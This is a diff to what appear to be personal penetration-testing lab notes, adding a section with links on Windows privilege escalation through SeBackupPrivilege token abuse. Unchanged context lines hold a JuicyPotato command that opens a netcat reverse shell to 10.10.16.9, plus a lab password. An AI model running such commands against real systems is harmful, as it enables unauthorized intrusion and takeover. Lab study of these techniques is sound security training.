@@ -7,6 +7,13 @@
 .\JuicyPotato.exe -t * -p c:\windows\system32\cmd.exe -a "/c c:\temp\nc.exe 10.10.16.9 80 -e cmd.exe" -l 1337
 ````
 
+# Privilege Escalation Abusing Tokens
+### HTB Academy missed the SeBackupPrivilege
+* https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens#sebackupprivilege-3.1.4
+* https://medium.com/r3d-buck3t/windows-privesc-with-sebackupprivilege-65d2cd1eb960
+* https://www.hackingarticles.in/windows-privilege-escalation-sebackupprivilege/
+* https://juggernaut-sec.com/sebackupprivilege/
+
 # Su administrator with password
 It's bizarre. `su - root pw:Welcome1!` in linux. But have to do another shell for windows
 ```
